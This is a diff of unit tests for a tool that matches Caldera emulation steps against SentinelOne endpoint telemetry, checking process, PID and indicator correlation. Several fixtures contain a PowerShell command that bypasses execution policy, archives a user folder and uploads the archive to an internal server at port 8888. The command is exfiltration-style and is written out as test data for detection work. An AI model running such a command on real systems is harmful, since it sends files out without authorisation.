@@ -5,7 +5,7 @@ import tempfile
 import unittest
 from pathlib import Path
 
-from correlate_s1 import correlate, write_results
+from correlate_s1 import command_correspondence, correlate, words, write_results
 
 
 class CorrelationTests(unittest.TestCase):
@@ -46,6 +46,35 @@ class CorrelationTests(unittest.TestCase):
         self.assertEqual(second["s1_assessment"], "no_matched_explore_evidence")
         self.assertNotIn("example-secret", str(result))
 
+    def test_matching_command_is_process_evidence_without_indicator(self):
+        self.report["steps"]["agent-a"]["steps"][0].update({
+            "command": "Compress-Archive -Path C:\\Users\\Public\\Supplies -DestinationPath C:\\Users\\Public\\supplies.zip -Force; Import-Module .\\upload.ps1; Upload-File -Uri http://10.77.29.10:8888/file/upload",
+            "pid": 10872,
+        })
+        self.explore["events"] = [{
+            "threat_id": "threat-a", "matched_time_utc": "2026-12-12T18:47:30Z",
+            "event": {"id": "process-upload", "eventType": "Process Creation",
+                      "processName": "powershell.exe", "pid": 10872,
+                      "processUniqueKey": "process-upload",
+                      "processCmd": "-ExecutionPolicy Bypass -C \"Compress-Archive -Path C:\\Users\\Public\\Supplies -DestinationPath C:\\Users\\Public\\supplies.zip -Force; Import-Module .\\upload.ps1; Upload-File -Uri http://10.77.29.10:8888/file/upload\""},
+        }]
+        self.explore["event_count"] = 1
+        first, second = correlate(self.report, [], self.explore)["results"]
+        self.assertEqual(first["s1_assessment"], "s1_process_observed")
+        self.assertEqual(first["command_evidence_status"], "matched")
+        self.assertEqual(first["matched_command_process_event_ids"], ["process-upload"])
+        self.assertTrue(first["matched_events"][0]["caldera_command_comparison"]["pid_matches"])
+        self.assertEqual(second["command_evidence_status"], "no_match_in_explore")
+
+    def test_truncated_command_matches_on_pid_and_distinctive_terms(self):
+        command = "Compress-Archive -Path C:\\Users\\Public\\Supplies -DestinationPath C:\\Users\\Public\\supplies.zip -Force; Import-Module upload.ps1; Upload-File -Uri http://10.77.29.10:8888/file/upload; " + "Write-Output extra_data; " * 80
+        step = {"pid": "10872", "_command": command, "_words": words(command)}
+        event = {"eventType": "Process Creation", "pid": 10872,
+                 "processCmd": "Compress-Archive -Path C:\\Users\\Public\\Supplies -DestinationPath C:\\Users\\Public\\supplies.zip -Force; Import-Module upload.ps1; Upload-File -Uri http://10.77.29.10:8888/file/upload"}
+        comparison = command_correspondence(step, event, "pid")
+        self.assertTrue(comparison["matched"])
+        self.assertLess(comparison["similarity"], 0.75)
+
     def test_time_only_indicator_is_ambiguous(self):
         self.explore["events"] = [
             {"matched_time_utc": "2026-12-12T18:47:30Z",
@@ -83,6 +112,7 @@ class CorrelationTests(unittest.TestCase):
     def test_empty_or_partial_explore_is_not_assessable(self):
         result = correlate(self.report, [], self.explore)
         self.assertTrue(all(row["s1_assessment"] == "not_assessable" for row in result["results"]))
+        self.assertTrue(all(row["command_evidence_status"] == "not_assessable" for row in result["results"]))
         self.explore["collection_status"] = "partial"
         result = correlate(self.report, [], self.explore)
         self.assertTrue(all(row["s1_assessment"] == "not_assessable" for row in result["results"]))
@@ -136,6 +166,30 @@ class CorrelationTests(unittest.TestCase):
         self.assertEqual(first["matched_specific_indicators"], [])
         self.assertEqual(second["matched_specific_indicators"], ["History Cleared"])
 
+    def test_late_descendant_does_not_inherit_finished_ability(self):
+        self.explore["events"] = [
+            {"threat_id": "threat-a", "matched_time_utc": "2026-12-12T18:47:55Z",
+             "event": {"id": "root", "eventType": "Process Creation", "pid": 9220,
+                       "processUniqueKey": "root"}},
+            {"threat_id": "threat-a", "matched_time_utc": "2026-12-12T18:48:04Z",
+             "event": {"id": "settling", "eventType": "File Creation",
+                       "processUniqueKey": "root"}},
+            {"threat_id": "threat-a", "matched_time_utc": "2026-12-12T18:48:46Z",
+             "event": {"id": "later-process", "eventType": "Process Creation",
+                       "processUniqueKey": "later", "parentProcessUniqueKey": "root"}},
+            {"threat_id": "threat-a", "matched_time_utc": "2026-12-12T18:48:47Z",
+             "event": {"id": "later-indicator", "eventType": "Behavioral Indicators",
+                       "indicatorName": "Service Create", "processUniqueKey": "later",
+                       "parentProcessUniqueKey": "root"}},
+        ]
+        first = correlate(self.report, [], self.explore)["results"][0]
+        ids = {event["event_id"] for event in first["matched_events"]}
+        self.assertIn("root", ids)
+        self.assertIn("settling", ids)
+        self.assertNotIn("later-process", ids)
+        self.assertNotIn("later-indicator", ids)
+        self.assertEqual(first["matched_specific_indicators"], [])
+
     def test_routine_time_overlap_is_not_ambiguous(self):
         self.explore["events"] = [
             {"matched_time_utc": "2026-12-12T18:47:30Z",
@@ -157,6 +211,23 @@ class CorrelationTests(unittest.TestCase):
             self.assertEqual((run_dir / "s1-ability-correlation.before-process-tree.csv").read_text(),
                              "previous CSV")
             self.assertIn("matched_descendant_event_count",
+                          (run_dir / "s1-ability-correlation.csv").read_text(encoding="utf-8-sig"))
+
+    def test_correlation_records_no_story_scope_and_current_agent_observation(self):
+        with tempfile.TemporaryDirectory() as directory:
+            run_dir = Path(directory)
+            explore = dict(self.explore, threat_ids_scanned=[],
+                           coverage_status="no_known_threat_stories")
+            (run_dir / "caldera-report.json").write_text(json.dumps(self.report), encoding="utf-8")
+            (run_dir / "s1-explore-events.json").write_text(json.dumps(explore), encoding="utf-8")
+            (run_dir / "s1-agent-status.json").write_text(json.dumps({
+                "observation": "found", "collected_at": "2026-12-12T19:30:00Z"}), encoding="utf-8")
+            output = write_results(run_dir)
+            self.assertEqual(output["s1_explore_coverage_status"], "no_known_threat_stories")
+            self.assertEqual(output["s1_agent_observation_at_collection"], "found")
+            self.assertTrue(all(row["s1_assessment"] == "not_assessable"
+                                for row in output["results"]))
+            self.assertIn("s1_explore_coverage_status",
                           (run_dir / "s1-ability-correlation.csv").read_text(encoding="utf-8-sig"))
 
 
